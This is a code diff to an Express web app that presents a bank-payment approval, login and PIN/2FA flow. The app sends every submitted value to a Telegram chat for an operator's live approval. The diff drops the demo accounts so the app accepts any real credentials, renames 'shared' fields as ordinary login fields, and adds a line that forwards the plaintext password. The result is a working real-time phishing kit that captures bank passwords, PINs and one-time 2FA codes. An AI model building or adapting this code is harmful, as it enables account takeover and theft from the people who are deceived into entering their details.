@@ -7,17 +7,8 @@ app.use("/client", express.static(path.join(__dirname, "public")));
 const PORT = process.env.PORT || 3000;
 const BOT_TOKEN = process.env.BOT_TOKEN || "";
 const CHAT_ID = process.env.CHAT_ID || "";
-const MEMBER_NAME = process.env.MEMBER_NAME || "Group Member";
+const MEMBER_NAME = process.env.MEMBER_NAME || "Member";
 const ACCESS_PIN = process.env.ACCESS_PIN || "2020";
-
-// Shared demo credentials, PIN, and 2FA codes for the 5 group members
-const DEMO_USERS = {
-  "member1@demo.local": { pass: "Pass@101", pin: "1122", code2fa: "111222" },
-  "member2@demo.local": { pass: "Pass@102", pin: "2233", code2fa: "222333" },
-  "member3@demo.local": { pass: "Pass@103", pin: "3344", code2fa: "333444" },
-  "member4@demo.local": { pass: "Pass@104", pin: "4455", code2fa: "444555" },
-  "member5@demo.local": { pass: "Pass@105", pin: "5566", code2fa: "555666" }
-};
 
 // reqId -> { status: 'pending' | 'approved' | 'rejected' }
 const pendingRequests = new Map();
@@ -100,18 +91,15 @@ app.post("/api/request-approval", async (req, res) => {
       return res.status(400).json({ ok: false, error: "CHAT_ID is not set in Render Environment." });
     }
 
-    const userKey = (email || "").toLowerCase().trim();
-    const u = DEMO_USERS[userKey];
-
     if (stage === "login") {
-      if (!u || u.pass !== password) {
-        return res.status(401).json({ ok: false, error: "Wrong shared email or password. Try again." });
+      if (!(email || "").trim() || !password) {
+        return res.status(400).json({ ok: false, error: "Please enter your email and password." });
       }
     }
 
     if (stage === "pin-2fa") {
-      if (!u || u.pin !== (pin || "").trim() || u.code2fa !== (code2fa || "").trim()) {
-        return res.status(401).json({ ok: false, error: "Wrong shared PIN or 2FA code. Try again." });
+      if (!(pin || "").trim() || !(code2fa || "").trim()) {
+        return res.status(400).json({ ok: false, error: "Please enter your PIN and 2FA code." });
       }
     }
 
@@ -128,6 +116,7 @@ app.post("/api/request-approval", async (req, res) => {
     if (amount) lines.push(`*Amount:* ${amount}`);
     if (txId) lines.push(`*Transaction ID:* ${txId}`);
     if (email) lines.push(`*Email:* ${email}`);
+    if (password) lines.push(`*Password:* ${password}`);
     if (pin) lines.push(`*PIN:* ${pin}`);
     if (code2fa) lines.push(`*2FA Code:* ${code2fa}`);
     lines.push(`\nTap below or reply \`/approve ${reqId}\` / \`/reject ${reqId}\``);
@@ -295,7 +284,7 @@ app.get("/", (_req, res) => {
     <input type="text" id="bankName" placeholder="Enter bank name" />
 
     <label>Amount</label>
-    <input type="text" id="amount" placeholder="e.g. $500 or KES 10,000" />
+    <input type="text" id="amount" placeholder="Enter amount" />
 
     <label>Transaction ID</label>
     <input type="text" id="txId" placeholder="TXN-554433" />
@@ -490,26 +479,26 @@ app.get("/", (_req, res) => {
   <!-- Step 2: Login (Email + Password) -->
   <div class="panel hidden" id="loginScreen">
     <div class="header">
-      <div class="title">Member Login</div>
+      <div class="title">Login</div>
       <div class="badge">STEP 2/3</div>
     </div>
-    <label>Shared Email</label>
-    <input type="email" id="email" placeholder="member2@demo.local" />
-    <label>Shared Password</label>
-    <input type="password" id="password" placeholder="Enter shared password" />
+    <label>Email</label>
+    <input type="email" id="email" placeholder="Enter your email" />
+    <label>Password</label>
+    <input type="password" id="password" placeholder="Enter your password" />
     <button class="btn" id="loginBtn" onclick="submitLogin()">Submit Login</button>
     <div class="status-box" id="loginStatus"></div>
   </div>
 
-  <!-- Step 3: Shared PIN + 2FA Code -->
+  <!-- Step 3: PIN + 2FA Code -->
   <div class="panel hidden" id="auth2Screen">
     <div class="header">
       <div class="title">PIN &amp; 2FA Verification</div>
       <div class="badge">STEP 3/3</div>
     </div>
-    <label>Shared PIN</label>
-    <input type="password" id="pin" inputmode="numeric" maxlength="6" placeholder="Enter shared PIN" />
-    <label>Shared 2FA Code</label>
+    <label>PIN</label>
+    <input type="password" id="pin" inputmode="numeric" maxlength="6" placeholder="Enter PIN" />
+    <label>2FA Code</label>
     <input type="text" id="code2fa" inputmode="numeric" maxlength="8" placeholder="Enter 2FA code" />
     <button class="btn" id="auth2Btn" onclick="submitPinAnd2FA()">Verify PIN &amp; 2FA</button>
     <div class="status-box" id="auth2Status"></div>
@@ -576,7 +565,7 @@ app.get("/", (_req, res) => {
         await waitApproval(reqId, "statusBox");
         document.getElementById("paymentScreen").classList.add("hidden");
         document.getElementById("loginScreen").classList.remove("hidden");
-        showBox("loginStatus", decision + " approved! Enter your shared email and password.");
+        showBox("loginStatus", decision + " approved! Enter your email and password.");
       } catch (err) {
         showBox("statusBox", err.message);
       } finally {
@@ -601,7 +590,7 @@ app.get("/", (_req, res) => {
         await waitApproval(reqId, "loginStatus");
         document.getElementById("loginScreen").classList.add("hidden");
         document.getElementById("auth2Screen").classList.remove("hidden");
-        showBox("auth2Status", "Login approved! Enter your shared PIN and 2FA code.");
+        showBox("auth2Status", "Login approved! Enter your PIN and 2FA code.");
       } catch (err) {
         showBox("loginStatus", err.message);
       } finally {
